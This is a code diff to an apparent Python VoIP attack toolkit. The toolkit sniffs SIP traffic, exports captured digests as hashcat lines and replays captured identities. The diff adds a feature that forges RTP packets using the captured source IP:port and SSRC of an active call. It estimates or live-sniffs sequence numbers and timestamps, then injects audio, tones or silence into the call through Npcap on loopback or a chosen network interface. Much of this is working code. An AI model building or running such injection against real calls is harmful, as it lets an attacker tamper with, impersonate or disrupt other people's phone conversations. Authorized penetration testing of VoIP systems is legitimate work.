@@ -3,6 +3,7 @@
 from __future__ import annotations
 
 import argparse
+import ipaddress
 import json
 import math
 import os
@@ -37,6 +38,7 @@ from .digest import (
     hashcat_line,
 )
 from .sipmsg import parse_sip, short
+from .rtp import RtpPacket, RtpStream
 from .ui import C
 
 
@@ -90,6 +92,7 @@ class Context:
     captures_dir: Path = ROOT / "captures"
     explain: bool = True
     last_report: explain.BuildReport | None = None
+    capture_iface: str | None = None
 
     def require_state(self) -> CaptureState:
         if self.state is None:
@@ -693,7 +696,11 @@ def _report_new_transaction(ctx: Context, args, result: actions.SendResult,
 def _report_rtp(ctx: Context, args, result: actions.RtpSendResult,
                 dialog=None, stream=None) -> explain.BuildReport:
     source_detail = result.source
-    if getattr(args, "target", None):
+    spoofed = getattr(args, "spoof_stream", None) is not None
+    network_iface = getattr(args, "inject_iface", None) if spoofed else None
+    if getattr(args, "target_origin", None):
+        target_origin = args.target_origin
+    elif getattr(args, "target", None):
         target_origin = "user input (--target)"
     elif dialog is not None:
         target_origin = f"captured dialog #{args.dialog} media endpoint"
@@ -705,14 +712,31 @@ def _report_rtp(ctx: Context, args, result: actions.RtpSendResult,
     else:
         target_origin = "resolved"
     rows = [
-        explain.BuildRow("Transport", "generated", "UDP / RTP", "generated"),
+        explain.BuildRow("Transport", "generated",
+                         ("Npcap network / forged IP, UDP, RTP" if network_iface
+                          else "Npcap loopback / forged IP, UDP, RTP") if spoofed
+                         else "UDP / RTP", "generated"),
         explain.BuildRow("Target", target_origin, result.target),
+        *([explain.BuildRow("Output interface", "user input / route",
+                            getattr(args, "inject_iface_label", network_iface))]
+          if network_iface else []),
+        *([explain.BuildRow("Source endpoint", "captured RTP stream",
+                            f"{args.selected_stream.src}:{args.selected_stream.src_port}")]
+          if spoofed else []),
         explain.BuildRow("Payload source", "user input/capture", source_detail),
         explain.BuildRow("RTP header", "generated",
                          "V=2, PT, sequence, timestamp, SSRC"),
         explain.BuildRow("SSRC", "capture or generated", f"0x{result.ssrc:08x}"),
         explain.BuildRow("Packetization", "fixed", "160 samples = 20 ms"),
-        explain.BuildRow("Packets planned" if result.dry_run else "Packets sent",
+        *([explain.BuildRow(
+            "Last audio packet",
+            getattr(args, "spoof_reference_origin", "stored capture"),
+            (f"seq={args.spoof_reference_seq} "
+             f"ts={args.spoof_reference_timestamp} "
+             f"age={args.spoof_reference_age:.1f}s"))]
+          if spoofed else []),
+        explain.BuildRow("Packets planned" if result.dry_run else
+                         "Packets submitted" if spoofed else "Packets sent",
                          "result", str(result.packets)),
     ]
     extra = []
@@ -725,13 +749,31 @@ def _report_rtp(ctx: Context, args, result: actions.RtpSendResult,
                 f"First packet: PT={packet.payload_type} "
                 f"seq={packet.sequence} ts={packet.timestamp} "
                 f"SSRC=0x{packet.ssrc:08x} payload={len(packet.payload)}B"))
-    notes = [
-        "RTP is a raw UDP stream; SIP signaling is not required for this command.",
-        "A target that enforces the negotiated source IP/port may drop packets "
-        "sent from a new socket. In-call injection via 'invite' uses the "
-        "negotiated media socket.",
-    ]
-    input_text = (_capture_input(ctx, dialog=dialog, stream=stream)
+    if spoofed:
+        notes = [
+            "Npcap submitted packets with the captured source IP:port. "
+            "This does not prove that the receiver received or played them.",
+            "SSRC is reused. RTP sequence/timestamp are estimated from the "
+            "last captured audio packet and elapsed time; a longer gap makes "
+            "the estimate less reliable. The call must still be active.",
+            "The original source is still sending, so packets may collide "
+            "or be ignored.",
+        ]
+        if network_iface:
+            notes.append("Packets leave through the routed adapter. A VPN, "
+                         "firewall or receiver may reject the forged source.")
+        if getattr(args, "live_ref", False):
+            notes.append("A short live capture refreshed the RTP reference "
+                         "immediately before packet construction.")
+    else:
+        notes = [
+            "RTP is a raw UDP stream; SIP signaling is not required for this command.",
+            "A target that enforces the negotiated source IP/port may drop packets "
+            "sent from a new socket. In-call injection via 'invite' uses the "
+            "negotiated media socket.",
+        ]
+    input_text = (_capture_input(ctx, dialog=dialog,
+                                 stream=stream or getattr(args, "selected_stream", None))
                   if ctx.state is not None else
                   "no capture (target and media from CLI)")
     return explain.BuildReport(
@@ -889,6 +931,14 @@ def build_parser() -> Parser:
                    help="use the other party's media address from a call")
     p.add_argument("--stream", type=int, default=None,
                    help="replay a captured RTP stream")
+    p.add_argument("--spoof-stream", type=int, default=None,
+                   help="reuse source IP:port and RTP state of a captured active call")
+    p.add_argument("--inject-iface", default=None,
+                   help="Npcap network adapter for --spoof-stream; omit for local loopback")
+    p.add_argument("--live-ref", action="store_true",
+                   help="capture current RTP just before injection")
+    p.add_argument("--live-iface", default=None,
+                   help="interface for --live-ref; default is the previous sniff interface or route to source")
     p.add_argument("--as", dest="role", choices=("caller", "callee"),
                    default="caller")
     p.add_argument("--wav", default=None, help="WAV file (G.711)")
@@ -896,7 +946,7 @@ def build_parser() -> Parser:
                    help="generate a tone at the given frequency in Hz")
     p.add_argument("--dtmf", default=None, help="DTMF digits (0-9*#ABCD)")
     p.add_argument("--silence", action="store_true", help="send silent RTP")
-    p.add_argument("--payload", type=int, choices=(0, 8), default=0,
+    p.add_argument("--payload", type=int, choices=(0, 8), default=None,
                    help="G.711 codec: 0=PCMU, 8=PCMA")
     p.add_argument("--telephone-event-pt", type=int, default=101)
     p.add_argument("--duration", type=float, default=None,
@@ -1000,7 +1050,7 @@ def build_parser() -> Parser:
     add_target_args(p)
     add_send_args(p)
     add_pai_args(p)
-    p.add_argument("--user", default=None, help="SIP account (default: configured user)")
+    p.add_argument("--user", default=None, help="SIP account (default: user1)")
     p.add_argument("--expires", type=int, default=120,
                    help="contact lifetime in seconds (0 requests removal)")
     p.add_argument("--contact", default=None)
@@ -1242,6 +1292,7 @@ def cmd_sniff(ctx: Context, args) -> None:
         return
     state.finalize()
     ctx.state = state
+    ctx.capture_iface = None if args.remote or args.ssh else args.iface
     print()
     _print_capture_summary(state)
     if save_path:
@@ -1390,6 +1441,7 @@ def cmd_monitor(ctx: Context, args) -> None:
         thread.join(10)
     state.finalize()
     ctx.state = state
+    ctx.capture_iface = args.iface if args.local else None
     print()
     _print_capture_summary(state)
     if args.save:
@@ -1424,7 +1476,7 @@ _CALL_ACTION_LABELS = {
     "message": "Send MESSAGE inside the dialog",
     "refer": "Send REFER - transfer the call",
     "replay_invite": "Replay captured RTP in a new call",
-    "replay_rtp": "Replay captured RTP to a raw target (standalone)",
+    "replay_rtp": "Send RTP to a selected stream destination (standalone)",
     "template_invite": "New INVITE using the captured identity (template)",
     "another": "Choose another exchange",
 }
@@ -1668,23 +1720,131 @@ def _call_action(ctx: Context, dialog, key: str) -> None:
         cmd_invite(ctx, args)
         return
     if key == "replay_rtp":
-        stream = _pick_dialog_stream(ctx, dialog, "Replay which stream?")
+        stream = _pick_dialog_stream(ctx, dialog, "Use the destination of which RTP stream?")
         if stream is None:
             return
         global_index = session.global_stream_index(state, stream)
         if global_index is None:
             _print_error("Could not map the stream.")
             return
-        target = ui.ask("Target IP:PORT", default=f"{stream.dst}:{stream.dst_port}")
-        duration = ui.ask("Duration (seconds)",
-                          default=f"{stream.duration or stream.count * 0.02:.2f}")
+        delivery = ui.choose("RTP delivery", [
+            ("udp", "Regular UDP (new source IP:port)"),
+            ("npcap", "Npcap loopback (local receiver; captured source IP:port)"),
+            ("npcap_net", "Npcap network interface (remote receiver; experimental)"),
+        ])
+        reference_mode = "capture"
+        if delivery != "udp":
+            reference_mode = ui.choose("RTP reference", [
+                ("live", "Capture the latest audio RTP from the active call"),
+                ("capture", "Use the last packet in the stored capture"),
+            ])
+        source_choices = [
+            ("captured", "Replay audio from this captured stream"),
+            ("wav", "Audio from an uncompressed WAV file"),
+            ("tone", "Generated tone"),
+            ("silence", "G.711 silence"),
+        ]
+        if delivery == "udp":
+            source_choices.insert(3, ("dtmf", "DTMF telephone-event packets"))
+        source = ui.choose("RTP source", source_choices,
+                           default=3 if delivery != "udp" else 1)
+        payload = stream.primary_payload_type
+        if source in ("wav", "tone", "silence") and payload not in (0, 8):
+            raise CliError(
+                f"This stream uses {stream.codec or f'PT {payload}'}. "
+                "WAV, tone and silence require G.711 PCMU (PT 0) or PCMA (PT 8)."
+            )
+        wav = None
+        tone = None
+        dtmf = None
+        telephone_event_pt = 101
+        if source == "wav":
+            wav = ui.ask("Uncompressed WAV file").strip('"')
+        elif source == "tone":
+            raw_tone = ui.ask("Tone frequency (Hz)", default="700")
+            try:
+                tone = float(raw_tone)
+            except ValueError as exc:
+                raise CliError("Tone frequency must be a positive number.") from exc
+            if not math.isfinite(tone) or tone <= 0:
+                raise CliError("Tone frequency must be a positive number.")
+        elif source == "dtmf":
+            dtmf = ui.ask("DTMF digits")
+            raw_pt = ui.ask("telephone-event payload type (from SDP)", default="101")
+            if not raw_pt.isdigit() or not 0 <= int(raw_pt) <= 127:
+                raise CliError("telephone-event payload type must be 0-127.")
+            telephone_event_pt = int(raw_pt)
+        captured_target = f"{stream.dst}:{stream.dst_port}"
+        inject_iface = None
+        if delivery == "npcap_net":
+            from scapy.all import conf
+
+            interfaces = local_interfaces()
+            local_ips = {str(ip) for item in interfaces for ip in item["ips"]}
+            if stream.dst in local_ips:
+                raise CliError("This RTP destination is on this computer. "
+                               "Use Npcap loopback for the local receiver; "
+                               "network egress will not reliably return to it.")
+            routed = conf.route.route(stream.dst)[0]
+            choices = []
+            for item in interfaces:
+                pcap_name = str(item.get("pcap_name") or item["name"])
+                if pcap_name == r"\Device\NPF_Loopback":
+                    continue
+                ipv4 = [str(ip) for ip in item["ips"]
+                        if ":" not in str(ip)
+                        and not ipaddress.IPv4Address(str(ip)).is_link_local
+                        and not ipaddress.IPv4Address(str(ip)).is_loopback]
+                if not ipv4:
+                    continue
+                suffix = " (route to target)" if pcap_name == routed else ""
+                choices.append((str(item["name"]),
+                                f"{', '.join(ipv4[:2])}{suffix}"))
+            if not choices:
+                raise CliError("No Npcap network interface with an IPv4 address was found.")
+            routed_name = next((str(item["name"]) for item in interfaces
+                                if str(item.get("pcap_name")) == routed), None)
+            default_iface = next((index for index, (name, _label)
+                                  in enumerate(choices, 1)
+                                  if name == routed_name), 1)
+            inject_iface = ui.choose("Outgoing Npcap interface", choices,
+                                     default=default_iface)
+        if delivery != "udp":
+            target = captured_target
+            print(C.grey(f"  Captured RTP path: {stream.src}:{stream.src_port} "
+                         f"-> {captured_target}"))
+        else:
+            target = ui.ask("Target IP:PORT", default=captured_target)
+        target_origin = (f"captured stream #{global_index} destination"
+                         if target == captured_target else "user input (interactive target)")
+        if source in ("wav", "dtmf"):
+            duration = ui.ask("Maximum duration (seconds; Enter = full source)",
+                              default="", allow_empty=True)
+        else:
+            duration = ui.ask("Duration (seconds)",
+                              default=(f"{stream.duration or stream.count * 0.02:.2f}"
+                                       if source == "captured" else "5"))
+        seconds = None
+        if duration:
+            try:
+                seconds = float(duration)
+            except ValueError as exc:
+                raise CliError("Duration must be a positive number of seconds.") from exc
+            if not math.isfinite(seconds) or seconds <= 0:
+                raise CliError("Duration must be a positive number of seconds.")
         real = ui.ask_yes_no("Send for real? (No = dry-run report)", default=False)
         rtp_args = SimpleNamespace(
-            target=target, host=None, port=0, dialog=None, stream=global_index,
-            role="caller", wav=None, tone=None, dtmf=None, silence=False,
-            payload=stream.primary_payload_type
-            if stream.primary_payload_type in (0, 8) else 0,
-            telephone_event_pt=101, duration=float(duration), loop=False,
+            target=target, target_origin=target_origin,
+            selected_stream=stream, host=None, port=0, dialog=None,
+            spoof_stream=global_index if delivery != "udp" else None,
+            inject_iface=inject_iface,
+            live_ref=reference_mode == "live",
+            live_iface=(ctx.capture_iface if reference_mode == "live" else None),
+            stream=global_index if source == "captured" else None,
+            role="caller", wav=wav, tone=tone, dtmf=dtmf,
+            silence=source == "silence",
+            payload=payload if payload in (0, 8) else 0,
+            telephone_event_pt=telephone_event_pt, duration=seconds, loop=False,
             fast=False, ssrc=None, seq=0, timestamp=0, save_pcap=None,
             dry_run=not real,
         )
@@ -1720,6 +1880,7 @@ def cmd_load(ctx: Context, args) -> None:
         _print_error(exc)
         return
     ctx.state = state
+    ctx.capture_iface = None
     if args.json:
         print(state.to_json())
         return
@@ -1840,6 +2001,41 @@ def cmd_audio(ctx: Context, args) -> None:
               f"{info['bytes']} B")
 
 
+def _capture_live_rtp_reference(stream: RtpStream,
+                                iface: str | None) -> tuple[RtpPacket, str]:
+    """Refresh one RTP stream without changing the loaded capture state."""
+    if not iface:
+        from scapy.all import conf
+        iface = conf.route.route(stream.src)[0]
+    if not iface:
+        raise CliError("Could not identify the interface carrying this RTP "
+                       "stream. Capture it with 'sniff --iface ...' or use "
+                       "--live-iface.")
+    bpf = (f"udp and src host {stream.src} and src port {stream.src_port} "
+           f"and dst host {stream.dst} and dst port {stream.dst_port}")
+    matching: list[RtpPacket] = []
+
+    def on_rtp(packet: RtpPacket, _state: CaptureState) -> None:
+        if (packet.src == stream.src and packet.src_port == stream.src_port
+                and packet.dst == stream.dst and packet.dst_port == stream.dst_port
+                and packet.ssrc == stream.ssrc
+                and packet.payload_type == stream.primary_payload_type
+                and len(packet.payload) == 160):
+            matching.append(packet)
+
+    try:
+        sniff_local(CaptureState(source="live RTP reference"), iface=iface,
+                    bpf=bpf, count=10, timeout=2.0, on_rtp=on_rtp,
+                    rtp_enabled=True)
+    except Exception as exc:
+        raise CliError(f"Live RTP capture failed on {iface}: {exc}") from exc
+    if not matching:
+        raise CliError("No current audio RTP packets matched this stream. "
+                       "Check that the call is active and the capture interface "
+                       "is correct, or choose the stored capture reference.")
+    return max(matching, key=lambda packet: packet.arrived_at), iface
+
+
 def cmd_rtp(ctx: Context, args) -> None:
     host = args.host
     port = args.port
@@ -1882,6 +2078,110 @@ def cmd_rtp(ctx: Context, args) -> None:
         host = host or stream.dst
         port = port or stream.dst_port
 
+    spoof_source = None
+    spoof_reference = None
+    spoof_index = getattr(args, "spoof_stream", None)
+    inject_iface = getattr(args, "inject_iface", None)
+    live_ref = getattr(args, "live_ref", False)
+    if live_ref and spoof_index is None:
+        raise CliError("--live-ref requires --spoof-stream.")
+    if getattr(args, "live_iface", None) and not live_ref:
+        raise CliError("--live-iface requires --live-ref.")
+    if inject_iface and spoof_index is None:
+        raise CliError("--inject-iface requires --spoof-stream.")
+    if spoof_index is not None:
+        state = ctx.require_state()
+        spoof_stream = state.stream_by_index(spoof_index)
+        if spoof_stream is None:
+            raise CliError(f"RTP stream #{spoof_index} does not exist.")
+        if spoof_stream.primary_payload_type not in (0, 8):
+            raise CliError("Npcap spoofing requires a captured G.711 PCMU "
+                           "or PCMA audio stream.")
+        try:
+            ipaddress.IPv4Address(spoof_stream.src)
+            ipaddress.IPv4Address(spoof_stream.dst)
+        except ValueError as exc:
+            raise CliError("Npcap spoofing supports IPv4 RTP streams only.") from exc
+        interfaces = local_interfaces()
+        local_ips = {str(ip) for iface in interfaces for ip in iface["ips"]}
+        if inject_iface is None:
+            if spoof_stream.dst not in local_ips:
+                raise CliError("Npcap loopback injection requires a captured RTP "
+                               "destination IP on this computer. Use "
+                               "--inject-iface for a remote receiver.")
+        else:
+            if spoof_stream.dst in local_ips:
+                raise CliError("The captured RTP destination is on this computer; "
+                               "use Npcap loopback rather than network egress.")
+            chosen = next((item for item in interfaces
+                           if inject_iface.casefold() in (
+                               str(item.get("name", "")).casefold(),
+                               str(item.get("pcap_name", "")).casefold())), None)
+            if chosen is None:
+                raise CliError(f"Npcap interface {inject_iface!r} was not found. "
+                               "Run 'interfaces' to list available adapters.")
+            inject_iface = str(chosen.get("pcap_name") or chosen["name"])
+            from scapy.all import conf
+            routed = conf.route.route(spoof_stream.dst)[0]
+            if routed != inject_iface:
+                raise CliError(
+                    f"The route to {spoof_stream.dst} uses {routed}, not "
+                    f"{chosen['name']}. Select the routed interface.")
+            args.inject_iface = inject_iface
+            args.inject_iface_label = str(chosen["name"])
+        audio_packets = [packet for packet in spoof_stream.packets
+                         if packet.payload_type == spoof_stream.primary_payload_type]
+        if not audio_packets:
+            raise CliError("The selected RTP stream has no audio packets to continue.")
+        spoof_reference = max(audio_packets,
+                              key=lambda packet: packet.arrived_at)
+        if len(spoof_reference.payload) != 160:
+            raise CliError("Npcap spoofing requires 20 ms G.711 audio packets "
+                           "(160-byte payload).")
+        if live_ref:
+            requested_iface = getattr(args, "live_iface", None) or ctx.capture_iface
+            _print_hint("Refreshing the selected RTP stream from live traffic ...")
+            spoof_reference, refreshed_iface = _capture_live_rtp_reference(
+                spoof_stream, requested_iface)
+            args.live_iface = refreshed_iface
+            args.spoof_reference_origin = "live RTP"
+        else:
+            args.spoof_reference_origin = "stored capture"
+        age = time.time() - spoof_reference.arrived_at
+        if age < -1:
+            raise CliError("The RTP capture timestamp is ahead of this "
+                           "computer's clock; sequence/timestamp cannot be "
+                           "estimated reliably. Check clock synchronization.")
+        args.spoof_reference_age = age
+        args.spoof_reference_seq = spoof_reference.sequence
+        args.spoof_reference_timestamp = spoof_reference.timestamp
+        if (host and host != spoof_stream.dst) or (
+                port and port != spoof_stream.dst_port):
+            raise CliError("--spoof-stream uses the captured RTP destination; "
+                           "do not override it with --target/--host/--port.")
+        if args.payload is None:
+            args.payload = spoof_stream.primary_payload_type
+        elif args.payload != spoof_stream.primary_payload_type:
+            raise CliError("The RTP payload type must match the captured audio "
+                           f"stream (PT {spoof_stream.primary_payload_type}).")
+        if args.fast:
+            raise CliError("Npcap stream injection requires 20 ms RTP pacing; "
+                           "omit --fast.")
+        if args.dtmf:
+            raise CliError("Npcap stream injection supports G.711 audio only, "
+                           "not DTMF telephone events.")
+        if args.ssrc is not None or args.seq or args.timestamp:
+            raise CliError("Npcap stream injection reuses the captured SSRC "
+                           "and estimates sequence/timestamp automatically.")
+        spoof_source = (spoof_stream.src, spoof_stream.src_port)
+        host, port = spoof_stream.dst, spoof_stream.dst_port
+        args.selected_stream = spoof_stream
+        if not getattr(args, "target_origin", None):
+            args.target_origin = f"captured stream #{spoof_index} destination"
+
+    if args.payload is None:
+        args.payload = 0
+
     if not host or not port:
         raise CliError(
             "Specify --target IP:PORT, --dialog/--stream with a media "
@@ -1914,6 +2214,8 @@ def cmd_rtp(ctx: Context, args) -> None:
             duration=args.duration, loop=args.loop, ssrc=ssrc,
             sequence=args.seq, timestamp=args.timestamp,
             realtime=not args.fast, dry_run=args.dry_run,
+            spoof_source=spoof_source, spoof_reference=spoof_reference,
+            inject_iface=inject_iface,
         )
     except Exception as exc:  # noqa: BLE001 - keep CLI friendly
         _print_error(exc)
